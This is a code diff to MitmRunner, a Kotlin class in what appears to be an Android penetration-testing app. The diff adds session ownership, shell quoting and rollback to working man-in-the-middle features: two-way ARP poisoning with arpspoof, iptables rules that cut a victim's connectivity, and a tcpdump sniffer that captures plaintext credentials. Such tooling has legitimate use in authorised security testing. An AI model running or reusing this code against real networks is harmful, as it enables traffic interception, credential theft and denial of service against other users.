@@ -5,8 +5,11 @@ import kotlinx.coroutines.flow.Flow
 import kotlinx.coroutines.sync.Mutex
 import kotlinx.coroutines.sync.withLock
 import kotlinx.coroutines.withContext
+import org.csploit.strix.core.Logger
 import org.csploit.strix.core.ProcessEvent
 import org.csploit.strix.core.ProcessManager
+import org.csploit.strix.core.ProcessTermination
+import org.csploit.strix.core.shellQuote
 import org.csploit.strix.data.MitmCommands.TETHER_FORWARD
 import org.csploit.strix.data.MitmCommands.cleanupCommands
 import org.csploit.strix.data.MitmCommands.killCommands
@@ -16,6 +19,7 @@ import org.csploit.strix.data.NetSnapshotParsing.parseChainRules
 import org.csploit.strix.data.NetSnapshotParsing.parsePolicy
 import org.csploit.strix.data.NetSnapshotParsing.sysctlValue
 import java.io.File
+import java.util.concurrent.ConcurrentHashMap
 import javax.inject.Inject
 import javax.inject.Singleton
 
@@ -55,6 +59,21 @@ class MitmRunner @Inject constructor(
     @Volatile
     private var snapshot: NetSnapshot? = null
 
+    /**
+     * Identifies the session allowed to mutate and restore the shared network
+     * configuration. A second session is rejected instead of restoring the
+     * first session's rules while it is still running.
+     */
+    @Volatile
+    private var activeOwner: String? = null
+
+    /**
+     * Kill rules are shared iptables state, just like the forwarding setup.
+     * Track their owner so a rejected second session cannot remove the active
+     * session's rules for an overlapping target.
+     */
+    private val killRuleOwners = ConcurrentHashMap<String, String>()
+
     fun exec(command: String): Flow<ProcessEvent> {
         return processManager.execute(command = command)
     }
@@ -65,7 +84,15 @@ class MitmRunner @Inject constructor(
      * never pile up copies. [cleanup] reverts whatever was applied, whether
      * setup finished or was cancelled part-way.
      */
-    suspend fun setup(mode: MitmMode, log: (String) -> Unit) = mutex.withLock {
+    suspend fun setup(owner: String, mode: MitmMode, log: (String) -> Unit) = mutex.withLock {
+        require(owner.isNotBlank()) { "MITM owner is required" }
+        check(activeOwner == null || activeOwner == owner) {
+            "Another MITM session is already active"
+        }
+
+        // Claim ownership before the first command so a partially failed setup
+        // can still be restored by the same owner.
+        activeOwner = owner
         val net = networkManager.detectNetwork()
             ?: error("No WiFi network detected")
         val iface = net.interfaceName
@@ -76,7 +103,13 @@ class MitmRunner @Inject constructor(
         }
         for (cmd in setupCommands(iface, gateway, mode)) {
             log("[+] $cmd")
-            run(cmd)
+            val result = run(cmd)
+            if (result.code != 0) {
+                // Keep the published single-host behavior: some Android
+                // variants return a non-zero status for a best-effort setup
+                // command even though the requested state was applied.
+                Logger.warning("MitmRunner: setup command returned ${result.code}: $cmd")
+            }
         }
     }
 
@@ -84,14 +117,30 @@ class MitmRunner @Inject constructor(
      * Revert everything [setup] may have changed: our NAT/REDIRECT rules and
      * the policy-routing rule (every copy), the default route if we added it,
      * FORWARD policy, tetherctrl_FORWARD rules, send_redirects, ip_forward.
-     * Non-cancellable and safe to call when setup never ran or ran partially.
+     * Non-cancellable. Only the owner that ran setup may restore the shared
+     * network state, so a rejected second session cannot break the active one.
      */
-    suspend fun cleanup(mode: MitmMode) = withContext(NonCancellable) {
+    suspend fun cleanup(owner: String, mode: MitmMode) = withContext(NonCancellable) {
         mutex.withLock {
+            if (activeOwner != owner) {
+                Logger.warning("MitmRunner: ignoring cleanup from non-owner '$owner'")
+                return@withLock
+            }
+
             val snap = snapshot
             val iface = snap?.iface
                 ?: networkManager.detectNetwork()?.interfaceName
                 ?: "wlan0"
+            // Remove only the KILL rules actually installed by this owner.
+            // A rejected second session never reaches this branch.
+            val ownedKillTargets = killRuleOwners.entries
+                .filter { it.value == owner }
+                .map { it.key }
+            for (target in ownedKillTargets) {
+                runCatching { removeKillRules(owner, target) }
+                    .onFailure { Logger.error("MITM kill-rule cleanup failed: ${it.message}") }
+            }
+
             for (cmd in cleanupCommands(iface, mode)) run(cmd)
 
             // Restore the surgically-flushed DROP-all rules, but only if netd
@@ -105,47 +154,110 @@ class MitmRunner @Inject constructor(
 
             for (cmd in restoreCommands(snap, iface)) run(cmd)
             snapshot = null
+            activeOwner = null
         }
     }
 
     /**
      * Drop traffic forwarded to/from the victim, killing their connectivity
-     * while we keep poisoning their ARP. Idempotent.
+     * while we keep poisoning their ARP. Idempotent and owner-scoped.
+     *
+     * If cancellation lands between two iptables commands, the partial rules
+     * are rolled back before this function returns.
      */
-    suspend fun applyKillRules(targetIp: String, log: (String) -> Unit) {
-        for (cmd in killCommands(targetIp, enable = true)) {
-            log("[+] $cmd")
-            run(cmd)
+    suspend fun applyKillRules(owner: String, targetIp: String, log: (String) -> Unit) {
+        check(activeOwner == owner) { "MITM kill rules require the active owner" }
+        val victim = NetworkTarget.requireIpv4(targetIp)
+        try {
+            for (cmd in killCommands(victim, enable = true)) {
+                log("[+] $cmd")
+                runChecked(cmd)
+            }
+            killRuleOwners[victim] = owner
+        } catch (failure: Throwable) {
+            withContext(NonCancellable) {
+                for (cmd in killCommands(victim, enable = false)) {
+                    run(cmd)
+                }
+            }
+            throw failure
         }
     }
 
-    /** Remove every copy of the kill rules for [targetIp]; never cancelled half-way. */
-    suspend fun removeKillRules(targetIp: String) = withContext(NonCancellable) {
-        for (cmd in killCommands(targetIp, enable = false)) run(cmd)
+    /**
+     * Remove every copy of the kill rules for [targetIp], but only when they
+     * were installed by [owner]. Never cancelled half-way.
+     */
+    suspend fun removeKillRules(owner: String, targetIp: String): Unit = withContext(NonCancellable) {
+        val victim = NetworkTarget.requireIpv4(targetIp)
+        val ruleOwner = killRuleOwners[victim]
+        if (ruleOwner != owner) {
+            Logger.warning(
+                "MitmRunner: ignoring kill-rule removal from non-owner '$owner' for $victim",
+            )
+            return@withContext
+        }
+
+        var failure: String? = null
+        for (cmd in killCommands(victim, enable = false)) {
+            val result = run(cmd)
+            if (result.code != 0 && failure == null) {
+                failure = "$cmd (exit ${result.code})"
+            }
+        }
+        if (failure == null) {
+            killRuleOwners.remove(victim, owner)
+        } else {
+            throw IllegalStateException("Could not remove kill rules for $victim: $failure")
+        }
     }
 
     /**
-     * Start arpspoof (long-running, absolute path, no ProcessManager prefix).
+     * Start arpspoof for one direction (long-running, absolute path).
+     *
+     * [reverse] poisons the gateway's cache entry for [targetIp], completing
+     * the two-sided ARP poison used by multi-target attacks.
      */
-    fun startArpSpoof(targetIp: String): Flow<ProcessEvent> {
+    fun startArpSpoof(targetIp: String, reverse: Boolean = false): Flow<ProcessEvent> {
         val net = networkManager.detectNetwork()
             ?: error("No WiFi network detected")
+        val victim = NetworkTarget.requireIpv4(targetIp)
+        val gateway = NetworkTarget.requireIpv4(net.gatewayIp)
+        val poisonTarget = if (reverse) gateway else victim
+        val poisonHost = if (reverse) victim else gateway
 
         return processManager.execute(
-            command = "${toolManager.toolsPath}bin/arpspoof -i ${net.interfaceName} -t $targetIp ${net.gatewayIp}",
+            command = buildString {
+                append(toolManager.toolsPath).append("bin/arpspoof")
+                append(" -i ").append(shellQuote(net.interfaceName))
+                append(" -t ").append(shellQuote(poisonTarget))
+                append(' ').append(shellQuote(poisonHost))
+            },
+            termination = ProcessTermination.INTERRUPT,
+            waitForTermination = true,
         )
     }
 
     /**
-     * Start tcpdump credential sniffer (absolute path).
+     * Start tcpdump credential sniffer (absolute path). The stdout stream and
+     * its BPF expression remain unchanged for the single-target flow.
      */
     fun startCredentialSniffer(targetIp: String): Flow<ProcessEvent> {
         val net = networkManager.detectNetwork()
             ?: error("No WiFi network detected")
+        val victim = NetworkTarget.requireIpv4(targetIp)
+        val filter = "host $victim and " +
+            "(port 80 or port 21 or port 23 or port 25 or port 110 or port 143 or port 8080)"
 
         return processManager.execute(
-            command = "${toolManager.toolsPath}bin/tcpdump -i ${net.interfaceName} -A -l -s 0 " +
-                "'host $targetIp and (port 80 or port 21 or port 23 or port 25 or port 110 or port 143 or port 8080)'",
+            command = buildString {
+                append(toolManager.toolsPath).append("bin/tcpdump")
+                append(" -i ").append(shellQuote(net.interfaceName))
+                append(" -A -l -s 0 ")
+                append(shellQuote(filter))
+            },
+            termination = ProcessTermination.INTERRUPT,
+            waitForTermination = true,
         )
     }
 
@@ -180,7 +292,7 @@ class MitmRunner @Inject constructor(
     private suspend fun run(command: String): CommandResult {
         val out = mutableListOf<String>()
         var code = 0
-        processManager.execute(command = command).collect { event ->
+        processManager.execute(command = command, waitForTermination = true).collect { event ->
             when (event) {
                 is ProcessEvent.StdoutLine -> out.add(event.line)
                 is ProcessEvent.StderrLine -> {}
@@ -189,6 +301,13 @@ class MitmRunner @Inject constructor(
             }
         }
         return CommandResult(code, out)
+    }
+
+    /** Run a state-changing command and fail when the shell reports an error. */
+    private suspend fun runChecked(command: String): CommandResult {
+        val result = run(command)
+        check(result.code == 0) { "$command failed with exit code ${result.code}" }
+        return result
     }
 
     private fun writeDnsEntries(entries: List<DnsEntry>) {
